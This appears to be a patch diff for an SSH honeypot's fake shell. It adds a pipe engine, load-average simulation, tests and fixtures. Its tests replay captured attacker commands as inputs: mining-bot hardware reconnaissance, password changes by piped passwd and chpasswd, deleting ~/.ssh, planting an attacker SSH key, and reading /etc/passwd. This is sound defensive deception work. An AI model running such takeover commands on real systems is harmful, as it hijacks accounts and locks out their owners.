++	run := func(args []string) {
++		if len(args) == 0 {
++			return
++		}
++		o, _, _, _ := fs.execOne(strings.Join(args, " "), answer, "")
++		b.WriteString(o)
++		if o != "" && !strings.HasSuffix(o, "\n") {
++			b.WriteByte('\n')
++		}
++	}
++	if repStr != "" {
++		for _, it := range items {
++			var args []string
++			for _, a := range cmdArgs {
++				args = append(args, strings.ReplaceAll(a, repStr, it))
++			}
++			run(args)
++		}
++		return b.String(), 0, true
++	}
++	if len(cmdArgs) == 0 {
++		cmdArgs = []string{"echo"} // bare xargs echoes its input
++	}
++	if per <= 0 {
++		per = len(items)
++		if per == 0 {
++			per = 1
++		}
++	}
++	for i := 0; i < len(items); i += per {
++		end := i + per
++		if end > len(items) {
++			end = len(items)
++		}
++		run(append(append([]string{}, cmdArgs...), items[i:end]...))
++	}
++	return b.String(), 0, true
++}
++
++// ---------------- printf ----------------
++
++func filterPrintf(tk []string) (string, int, bool) {
++	if len(tk) < 2 {
++		return "", 0, false
++	}
++	return fmtExpand(unescape(tk[1]), tk[2:]), 0, true
++}
++
++// fmtExpand expands a printf format with %s/%d/%f/%u/%x/%% against args,
++// repeating the format while args remain (like real printf).
++func fmtExpand(format string, args []string) string {
++	if len(args) == 0 {
++		return format
++	}
++	var out strings.Builder
++	ai := 0
++	for ai < len(args) {
++		var once strings.Builder
++		consumed := 0
++		for i := 0; i < len(format); i++ {
++			if format[i] == '%' && i+1 < len(format) {
++				if format[i+1] == '%' {
++					once.WriteByte('%')
++					i++
++					continue
++				}
++				j := i + 1
++				for j < len(format) && !strings.ContainsRune("sdifuxXb", rune(format[j])) {
++					j++
++				}
++				if j >= len(format) {
++					once.WriteByte(format[i])
++					continue
++				}
++				v := args[ai]
++				ai++
++				consumed++
++				switch format[j] {
++				case 'd', 'i', 'u':
++					n, _ := strconv.Atoi(strings.TrimSpace(v))
++					once.WriteString(strconv.Itoa(n))
++				case 'f':
++					f, _ := strconv.ParseFloat(strings.TrimSpace(v), 64)
++					once.WriteString(strconv.FormatFloat(f, 'f', -1, 64))
++				default:
++					once.WriteString(v)
++				}
++				i = j
++				continue
++			}
++			once.WriteByte(format[i])
++		}
++		out.WriteString(once.String())
++		if consumed == 0 {
++			break
++		}
++	}
++	return out.String()
++}
+diff --git a/internal/protocols/strategies/SSH/pipex_test.go b/internal/protocols/strategies/SSH/pipex_test.go
+new file mode 100644
+index 0000000..be2f275
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/pipex_test.go
+@@ -0,0 +1,353 @@
++// ATLAS//ICE addition: deterministic pipe engine + account state tests.
++// Fixture expectations under testdata/exp were produced by real ubuntu:22.04
++// tools (scripts/gen-shell-fixtures.sh), never written by hand.
++package SSH
++
++import (
++	"os"
++	"path/filepath"
++	"strconv"
++	"strings"
++	"testing"
++)
++
++// fixtureAnswer serves testdata/<name>.txt for the synthetic `catf <name>`
++// head used to stand a fixture in for a pipeline's first command, plus the
++// YAML-style fixed answers Session A needs.
++func fixtureAnswer(cmd string) (string, string) {
++	if strings.HasPrefix(cmd, "catf ") {
++		b, err := os.ReadFile(filepath.Join("testdata", strings.TrimPrefix(cmd, "catf ")+".txt"))
++		if err != nil {
++			return "", ""
++		}
++		return string(b), "fixture"
++	}
++	return stubAnswer(cmd)
++}
++
++// runFixture runs the filter stages of a spec pipeline over the fixture text
++// the way execPipe would: stage by stage through runFilter.
++func runFixture(t *testing.T, fs *fakeFS, fixture, pipeline string) (string, int) {
++	b, err := os.ReadFile(filepath.Join("testdata", fixture))
++	if err != nil {
++		t.Fatalf("fixture %s: %v", fixture, err)
++	}
++	out := string(b)
++	code := 0
++	for _, seg := range splitPipe(pipeline) {
++		tk := tokensVars(seg, fs.vars)
++		filtered, c, isFilter := fs.runFilter(tk, out, fixtureAnswer)
++		if !isFilter {
++			t.Fatalf("stage %q is not a handled filter", seg)
++		}
++		out, code = filtered, c
++	}
++	return out, code
++}
++
++func TestFixturePipelines(t *testing.T) {
++	b, err := os.ReadFile("testdata/specs.txt")
++	if err != nil {
++		t.Fatalf("specs: %v", err)
++	}
++	for _, line := range strings.Split(string(b), "\n") {
++		line = strings.TrimSpace(line)
++		if line == "" || strings.HasPrefix(line, "#") {
++			continue
++		}
++		parts := strings.SplitN(line, "|", 3)
++		if len(parts) != 3 {
++			t.Fatalf("bad spec line: %q", line)
++		}
++		name, fixture, pipeline := parts[0], parts[1], parts[2]
++		fs := newFakeFS("root", "1.2.3.4")
++		got, code := runFixture(t, fs, fixture, pipeline)
++
++		exp, err := os.ReadFile(filepath.Join("testdata/exp", name+".txt"))
++		if err != nil {
++			t.Fatalf("%s: expected file: %v", name, err)
++		}
++		if got != string(exp) {
++			t.Fatalf("%s: output mismatch\n got: %q\nwant: %q", name, got, string(exp))
++		}
++		if eb, err := os.ReadFile(filepath.Join("testdata/exp", name+".exit")); err == nil {
++			want, _ := strconv.Atoi(strings.TrimSpace(string(eb)))
++			if code != want {
++				t.Fatalf("%s: exit %d, want %d", name, code, want)
++			}
++		}
++	}
++}
++
++// The mining-bot recon sequence, verbatim. It must answer byte-identically
++// on every replay — that was the Session A defect.
++var sessionA = []string{
++	`uname -s -v -n -r -m`,
++	`lscpu | egrep "Model name:" | cut -d ' ' -f 14-`,
++	`lspci | egrep VGA | grep Radeon | wc -l | head -c 1`,
++	`lspci | egrep VGA && lspci | grep 3D`,
++	`uptime | grep -ohe 'up .*' | sed 's/,//g' | awk '{ print $2" "$3 }'`,
++	`nvidia-smi -q | grep "Product Name"`,
++	`uname -m | awk '{printf $1}'`,
++	`nproc`,
++	`uname -n | awk '{printf $1}'`,
++}
++
++func sessionAAnswer(cmd string) (string, string) {
++	switch cmd {
++	case "lscpu":
++		b, _ := os.ReadFile("testdata/lscpu.txt")
++		return string(b), "lscpu"
++	case "lspci":
++		b, _ := os.ReadFile("testdata/lspci.txt")
++		return string(b), "lspci"
++	case "uptime":
++		b, _ := os.ReadFile("testdata/uptime.txt")
++		return string(b), "uptime"
++	case "nvidia-smi -q":
++		b, _ := os.ReadFile("testdata/nvq.txt")
++		return string(b), "nvq"
++	}
++	return stubAnswer(cmd)
++}
++
++func execLines(fs *fakeFS, lines []string) []string {
++	var outs []string
++	for _, l := range lines {
++		o, _ := fs.exec(l, sessionAAnswer)
++		outs = append(outs, o)
++	}
++	return outs
++}
++
++func TestSessionAByteIdentical(t *testing.T) {
++	fs := newFakeFS("root", "1.2.3.4")
++	first := execLines(fs, sessionA)
++	second := execLines(fs, sessionA)
++	for i := range first {
++		if first[i] != second[i] {
++			t.Fatalf("line %d differs on replay:\n1: %q\n2: %q", i, first[i], second[i])
++		}
++	}
++	// and across a fresh session state too
++	fs2 := newFakeFS("root", "9.9.9.9")
++	third := execLines(fs2, sessionA)
++	for i := range first {
++		if first[i] != third[i] {
++			t.Fatalf("line %d differs across sessions:\n1: %q\n3: %q", i, first[i], third[i])
++		}
++	}
++}
++
++func TestSessionAValues(t *testing.T) {
++	fs := newFakeFS("root", "1.2.3.4")
++	outs := execLines(fs, sessionA)
++
++	// `uname -s -v -n -r -m` prints in canonical order s n r v m
++	wantUname := "Linux backup-office 5.15.0-91-generic " + machine.KernelVer + " x86_64"
++	if outs[0] != wantUname+"\n" {
++		t.Fatalf("uname combo: %q", outs[0])
++	}
++	// cut keeps the fixture's real column alignment (leading spaces and all)
++	want, _ := os.ReadFile("testdata/exp/lscpu_model_cut.txt")
++	if outs[1] != string(want) {
++		t.Fatalf("lscpu|cut: %q, want %q", outs[1], string(want))
++	}
++	// no Radeon in the profile: "0" with NO trailing newline
++	if outs[2] != "0" {
++		t.Fatalf("radeon count: %q, want %q", outs[2], "0")
++	}
++	// && runs `lspci | grep 3D` because egrep VGA matched; this profile's
++	// A100s show up as 3D controllers → output = VGA line + 3D lines
++	expV, _ := os.ReadFile("testdata/exp/lspci_vga.txt")
++	exp3, _ := os.ReadFile("testdata/exp/lspci_3d.txt")
++	if outs[3] != string(expV)+string(exp3) {
++		t.Fatalf("VGA&&3D: %q, want %q", outs[3], string(expV)+string(exp3))
++	}
++	// uptime pipeline vs fixture
++	expU, _ := os.ReadFile("testdata/exp/uptime_up_sed_awk.txt")
++	if outs[4] != string(expU) {
++		t.Fatalf("uptime pipeline: %q, want %q", outs[4], string(expU))
++	}
++	expN, _ := os.ReadFile("testdata/exp/nvq_product.txt")
++	if outs[5] != string(expN) {
++		t.Fatalf("nvidia-smi: %q, want %q", outs[5], string(expN))
++	}
++	// awk printf: no trailing newline
++	if outs[6] != "x86_64" {
++		t.Fatalf("uname -m | awk printf: %q", outs[6])
++	}
++	if outs[7] != "64\n" {
++		t.Fatalf("nproc: %q", outs[7])
++	}
++	if outs[8] != "backup-office" {
++		t.Fatalf("uname -n | awk printf: %q", outs[8])
++	}
++}
++
++func TestGrepExitCodesDriveAndOr(t *testing.T) {
++	fs := newFakeFS("root", "1.2.3.4")
++	// grep found something → && runs, || doesn't
++	out := runWith(fs, `lspci | egrep VGA && echo FOUND`, sessionAAnswer)
++	if !strings.Contains(out, "FOUND") {
++		t.Fatalf("&& after match: %q", out)
++	}
++	out = runWith(fs, `lspci | grep Radeon || echo MISSING`, sessionAAnswer)
++	if !strings.Contains(out, "MISSING") {
++		t.Fatalf("|| after no match: %q", out)
++	}
++	out = runWith(fs, `lspci | grep Radeon && echo FOUND`, sessionAAnswer)
++	if strings.Contains(out, "FOUND") {
++		t.Fatalf("&& should skip after grep failed: %q", out)
++	}
++}
++
++func runWith(fs *fakeFS, line string, answer func(string) (string, string)) string {
++	o, _ := fs.exec(line, answer)
++	return o
++}
++
++// ---------------- Session B: take-over bot ----------------
++
++func TestPasswdPiped(t *testing.T) {
++	wipeAccounts(t)
++	fs := newFakeFS("root", "5.6.7.8")
++	out := runWith(fs, `echo -e "newpw123\nnewpw123" | passwd`, stubAnswer)
++	if !strings.Contains(out, "password updated successfully") {
++		t.Fatalf("piped passwd: %q", out)
++	}
++	if !acctCheckCurrent("root", "newpw123") {
++		t.Fatalf("new password not stored")
++	}
++	// old password rejected under realism
++	if acctCheckCurrent("root", "whatever-was-before") {
++		t.Fatalf("old password still accepted")
++	}
++	// mismatch case, byte-exact Ubuntu text
++	out = runWith(fs, `echo -e "aaa\nbbb" | passwd`, stubAnswer)
++	if !strings.Contains(out, "Sorry, passwords do not match.") ||
++		!strings.Contains(out, "passwd: password unchanged") {
++		t.Fatalf("mismatch output: %q", out)
++	}
++}
++
++func TestChpasswdHeredoc(t *testing.T) {
++	wipeAccounts(t)
++	fs := newFakeFS("superset", "7.7.7.7")
++	// chpasswd <<'__GPW__' over four terminal lines
++	runWith(fs, "chpasswd <<'__GPW__'", stubAnswer)
++	runWith(fs, "superset:GPW-new-pass-1", stubAnswer)
++	out := runWith(fs, "__GPW__", stubAnswer)
++	if out != "" {
++		t.Fatalf("successful chpasswd prints nothing: %q", out)
++	}
++	if !acctCheckCurrent("superset", "GPW-new-pass-1") {
++		t.Fatalf("chpasswd heredoc did not set the password")
++	}
++}
++
++func TestPasswdInteractive(t *testing.T) {
++	wipeAccounts(t)
++	fs := newFakeFS("root", "8.8.8.8")
++	out := runWith(fs, "passwd", stubAnswer)
++	if out != "New password: \n" && out != "New password: " {
++		t.Fatalf("first prompt: %q", out)
++	}
++	out = runWith(fs, "pw-one", stubAnswer)
++	if !strings.Contains(out, "Retype new password:") {
++		t.Fatalf("second prompt: %q", out)
++	}
++	out = runWith(fs, "pw-one", stubAnswer)
++	if !strings.Contains(out, "password updated successfully") {
++		t.Fatalf("final: %q", out)
++	}
++	if !acctCheckCurrent("root", "pw-one") {
++		t.Fatalf("interactive passwd did not store")
++	}
++}
++
++func TestAuthorizedKeysFlow(t *testing.T) {
++	wipeAccounts(t)
++	fs := newFakeFS("root", "6.6.6.6")
++	runWith(fs, `cd ~; chattr -ia .ssh; lockr -ia .ssh; rm -rf .ssh && mkdir .ssh`, stubAnswer)
++	runWith(fs, `echo "ssh-rsa AAAAB3FAKEKEYFAKEKEY bot@net" >> .ssh/authorized_keys`, stubAnswer)
++	out := runWith(fs, `cat .ssh/authorized_keys`, stubAnswer)
++	if !strings.Contains(out, "AAAAB3FAKEKEYFAKEKEY") {
++		t.Fatalf("planted key not visible: %q", out)
++	}
++	// a fresh filesystem (same user) still shows it — account store
++	fs2 := newFakeFS("root", "9.9.9.9")
++	out = runWith(fs2, `cat /root/.ssh/authorized_keys`, stubAnswer)
++	if !strings.Contains(out, "AAAAB3FAKEKEYFAKEKEY") {
++		t.Fatalf("planted key lost across fs instances: %q", out)
++	}
++	// and rm -rf stays gone
++	runWith(fs2, `rm -rf ~/.ssh`, stubAnswer)
++	fs3 := newFakeFS("root", "1.1.1.1")
++	out = runWith(fs3, `cat /root/.ssh/authorized_keys`, stubAnswer)
++	if strings.Contains(out, "AAAAB3FAKEKEY") || strings.Contains(out, "backup@office") {
++		t.Fatalf("deleted keys resurrected: %q", out)
++	}
++}
++
++func TestVarsHeredocForLoop(t *testing.T) {
++	fs := newFakeFS("root", "3.3.3.3")
++	// VAR=x prefix
++	out := runWith(fs, `FOO=bar; echo $FOO`, stubAnswer)
++	if !strings.Contains(out, "bar") {
++		t.Fatalf("var assignment: %q", out)
++	}
++	// quoted var stays literal in single quotes
++	out = runWith(fs, `echo '$FOO'`, stubAnswer)
++	if !strings.Contains(out, "$FOO") {
++		t.Fatalf("single-quoted var: %q", out)
++	}
++	// for loop over an explicit list
++	out = runWith(fs, `for f in a b c; do echo "got $f"; done`, stubAnswer)
++	if out != "got a\ngot b\ngot c\n" {
++		t.Fatalf("for loop: %q", out)
++	}
++	// for over a glob
++	run(fs, `mkdir -p /tmp/gd; echo 1 > /tmp/gd/x; echo 1 > /tmp/gd/y`)
++	out = runWith(fs, `for f in /tmp/gd/*; do echo $f; done`, stubAnswer)
++	if !strings.Contains(out, "/tmp/gd/x") || !strings.Contains(out, "/tmp/gd/y") {
++		t.Fatalf("glob for: %q", out)
++	}
++	// heredoc to cat echoes the body
++	runWith(fs, `cat <<EOF`, stubAnswer)
++	runWith(fs, `line one`, stubAnswer)
++	out = runWith(fs, `EOF`, stubAnswer)
++	if !strings.Contains(out, "line one") {
++		t.Fatalf("heredoc cat: %q", out)
++	}
++}
++
++func TestFilterFallback(t *testing.T) {
++	fs := newFakeFS("root", "4.4.4.4")
++	// an unhandled stage falls through to execOne → the answer table, no error
++	seen := ""
++	answer := func(s string) (string, string) {
++		seen = s
++		return "AI-ANSWER", "LLMHoneypot"
++	}
++	out, _ := fs.exec(`cat /etc/passwd | jq .users`, answer)
++	if !strings.Contains(out, "AI-ANSWER") {
++		t.Fatalf("fallback did not reach the AI: %q (saw %q)", out, seen)
++	}
++}
++
++func TestMarkerEchoIsLiteral(t *testing.T) {
++	fs := newFakeFS("root", "2.2.2.2")
++	out := runWith(fs, `echo __RP_A__; echo "___GSCAN_END___"`, stubAnswer)
++	if out != "__RP_A__\n___GSCAN_END___\n" {
++		t.Fatalf("markers: %q", out)
++	}
++}
++
++func wipeAccounts(t *testing.T) {
++	t.Helper()
++	accounts.Lock()
++	defer accounts.Unlock()
++	accounts.u = map[string]*acctUser{}
++	accounts.loaded = true
++}
+diff --git a/internal/protocols/strategies/SSH/sessionvars.go b/internal/protocols/strategies/SSH/sessionvars.go
+index 6ab45ac..00b3052 100644
+--- a/internal/protocols/strategies/SSH/sessionvars.go
++++ b/internal/protocols/strategies/SSH/sessionvars.go
+@@ -115,11 +115,11 @@ func (v *sessionVars) render(out string, groups []string) string {
+ 		case "up_dh":
+ 			return upDaysHours(v.upSeconds())
+ 		case "load1":
+-			return "0.08"
++			return loadAvg(1)
+ 		case "load5":
+-			return "0.05"
++			return loadAvg(5)
+ 		case "load15":
+-			return "0.02"
++			return loadAvg(15)
+ 		case "sleep":
+ 			if n, err := strconv.Atoi(arg); err == nil && n > 0 && n <= 30 {
+ 				time.Sleep(time.Duration(n) * time.Second)
+@@ -168,3 +168,24 @@ func (v *sessionVars) render(out string, groups []string) string {
+ 		return slot
+ 	})
+ }
++
++// loadAvg reports a deterministic per-minute load average: the N-minute
++// value is the mean of per-minute jitters over its window, so consecutive
++// calls in the same minute agree and neighbouring minutes drift smoothly —
++// like a real box whose load never contradicts itself.
++func loadAvg(windowMin int) string {
++	if windowMin <= 0 {
++		windowMin = 1
++	}
++	now := time.Now().Unix() / 60
++	var sum float64
++	for i := int64(0); i < int64(windowMin); i++ {
++		// per-minute jitter in [0, 0.4): hash the minute, no clock fuzzing
++		h := uint64(now-i) * 2654435761
++		h ^= h >> 29
++		h *= 0xbf58476d1ce4e5b9
++		h ^= h >> 32
++		sum += float64(h%1000) / 1000.0 * 0.4
++	}
++	return fmt.Sprintf("%.2f", 0.05+sum/float64(windowMin))
++}
+diff --git a/internal/protocols/strategies/SSH/ssh.go b/internal/protocols/strategies/SSH/ssh.go
+index d57c248..3932495 100644
+--- a/internal/protocols/strategies/SSH/ssh.go
++++ b/internal/protocols/strategies/SSH/ssh.go
+@@ -41,7 +41,7 @@ func (sshStrategy *SSHStrategy) Init(servConf parser.BeelzebubServiceConfigurati
+ 				host, port, _ := net.SplitHostPort(sess.RemoteAddr().String())
+ 				sessionKey := "SSH" + host + sess.User()
+ 				sessVars := newSessionVars(sess)
+-				sessVars.fs = getFakeFS(sessionKey)
++				sessVars.fs = getFakeFS(sessionKey, sess.User(), host)
+ 
+ 				var histories []plugins.Message
+ 				if sshStrategy.Sessions.HasKey(sessionKey) {
+@@ -50,12 +50,19 @@ func (sshStrategy *SSHStrategy) Init(servConf parser.BeelzebubServiceConfigurati
+ 
+ 				// answerOne runs the YAML command table (+ optional LLM plugin)
+ 				// on one simple command, like the old inner loop did.
++				// answerOne runs the YAML command table (+ optional LLM plugin)
++				// on one simple command, like the old inner loop did. Plugin
++				// answers go through the shared cache so repeated identical
++				// commands answer byte-identically across sessions.
+ 				answerOne := func(input string) (string, string) {
+ 					for _, command := range servConf.Commands {
+ 						if command.Regex.MatchString(input) {
+ 							commandOutput := sessVars.render(command.Handler, command.Regex.FindStringSubmatch(input))
+ 							if command.Plugin != "" {
+ 								if cp, ok := plugin.GetCommand(command.Plugin); ok {
++									if hit, ok := aiCached(input); ok {
++										return hit, command.Name
++									}
+ 									output, err := cp.Execute(context.Background(), plugin.CommandRequest{
+ 										Command:  input,
+ 										ClientIP: host,
+@@ -69,6 +76,7 @@ func (sshStrategy *SSHStrategy) Init(servConf parser.BeelzebubServiceConfigurati
+ 									} else {
+ 										commandOutput = output
+ 									}
++									aiStore(input, commandOutput)
+ 								} else {
+ 									log.Warnf("unknown plugin %q, skipping", command.Plugin)
+ 								}
+@@ -87,7 +95,7 @@ func (sshStrategy *SSHStrategy) Init(servConf parser.BeelzebubServiceConfigurati
+ 					newEntries = append(newEntries, plugins.Message{Role: plugins.ASSISTANT.String(), Content: commandOutput})
+ 					// Append the new entries to the store.
+ 					sshStrategy.Sessions.Append(sessionKey, newEntries...)
+-					sess.Write(append([]byte(commandOutput), '\n'))
++					sess.Write([]byte(commandOutput))
+ 					tr.TraceEvent(tracer.Event{
+ 						Msg:           "SSH Raw Command",
+ 						Protocol:      tracer.SSH.String(),
+@@ -136,7 +144,7 @@ func (sshStrategy *SSHStrategy) Init(servConf parser.BeelzebubServiceConfigurati
+ 					sshStrategy.Sessions.Append(sessionKey, newEntries...)
+ 					histories = append(histories, newEntries...)
+ 
+-					terminal.Write(append([]byte(commandOutput), '\n'))
++					terminal.Write([]byte(commandOutput))
+ 
+ 					tr.TraceEvent(tracer.Event{
+ 						Msg:           "SSH Terminal Session Interaction",
+@@ -183,6 +191,12 @@ func (sshStrategy *SSHStrategy) Init(servConf parser.BeelzebubServiceConfigurati
+ 				}
+ 				// ATLAS//ICE: also let in an IP, or a password, that keeps trying (see persistence.go)
+ 				persistent := admitPersistent.admit(host, password, time.Now())
++				// ATLAS//ICE: SHELL_PASSWORD_REALISM (default on) — once the
++				// attacker changes a password only the last-set one admits,
++				// like a real sshd
++				if ok, decided := acctAdmit(ctx.User(), password); decided {
++					return ok
++				}
+ 				return matched || persistent
+ 			},
+ 		}
+diff --git a/internal/protocols/strategies/SSH/testdata/cpuinfo.txt b/internal/protocols/strategies/SSH/testdata/cpuinfo.txt
+new file mode 100644
+index 0000000..436789c
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/cpuinfo.txt
+@@ -0,0 +1,64 @@
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_model_head.txt b/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_model_head.txt
+new file mode 100644
+index 0000000..991a6dc
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_model_head.txt
+@@ -0,0 +1,3 @@
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
++model name	: Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_model_uniq.txt b/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_model_uniq.txt
+new file mode 100644
+index 0000000..d00491f
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_model_uniq.txt
+@@ -0,0 +1 @@
++1
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_proc_c.exit b/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_proc_c.exit
+new file mode 100644
+index 0000000..d00491f
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_proc_c.exit
+@@ -0,0 +1 @@
++1
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_proc_c.txt b/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_proc_c.txt
+new file mode 100644
+index 0000000..573541a
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_proc_c.txt
+@@ -0,0 +1 @@
++0
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_proc_wc.txt b/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_proc_wc.txt
+new file mode 100644
+index 0000000..573541a
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/cpuinfo_proc_wc.txt
+@@ -0,0 +1 @@
++0
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/free_m_tail_awk.txt b/internal/protocols/strategies/SSH/testdata/exp/free_m_tail_awk.txt
+new file mode 100644
+index 0000000..252cb66
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/free_m_tail_awk.txt
+@@ -0,0 +1 @@
++8192
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lscpu_cut_1_3.txt b/internal/protocols/strategies/SSH/testdata/exp/lscpu_cut_1_3.txt
+new file mode 100644
+index 0000000..88f7d8d
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lscpu_cut_1_3.txt
+@@ -0,0 +1,5 @@
++Architecture:  
++  CPU
++  Address
++  Byte
++CPU(s):  
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lscpu_grep_m_vendor.txt b/internal/protocols/strategies/SSH/testdata/exp/lscpu_grep_m_vendor.txt
+new file mode 100644
+index 0000000..c14d8a6
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lscpu_grep_m_vendor.txt
+@@ -0,0 +1 @@
++Vendor ID:               GenuineIntel
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lscpu_grep_w_sock.txt b/internal/protocols/strategies/SSH/testdata/exp/lscpu_grep_w_sock.txt
+new file mode 100644
+index 0000000..0cfbf08
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lscpu_grep_w_sock.txt
+@@ -0,0 +1 @@
++2
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lscpu_head_c.txt b/internal/protocols/strategies/SSH/testdata/exp/lscpu_head_c.txt
+new file mode 100644
+index 0000000..089c49b
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lscpu_head_c.txt
+@@ -0,0 +1 @@
++Architecture:       
+\ No newline at end of file
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lscpu_model_cut.txt b/internal/protocols/strategies/SSH/testdata/exp/lscpu_model_cut.txt
+new file mode 100644
+index 0000000..3e94086
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lscpu_model_cut.txt
+@@ -0,0 +1 @@
++  Intel(R) Xeon(R) Gold 6326 CPU @ 2.90GHz
+diff --git a/internal/protocols/strategies/SSH/testdata/exp/lscpu_numa_cut.txt b/internal/protocols/strategies/SSH/testdata/exp/lscpu_numa_cut.txt
+new file mode 100644
+index 0000000..1f8c977
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/testdata/exp/lscpu_numa_cut.txt
+@@ -0,0 +1,2 @@
++
++2
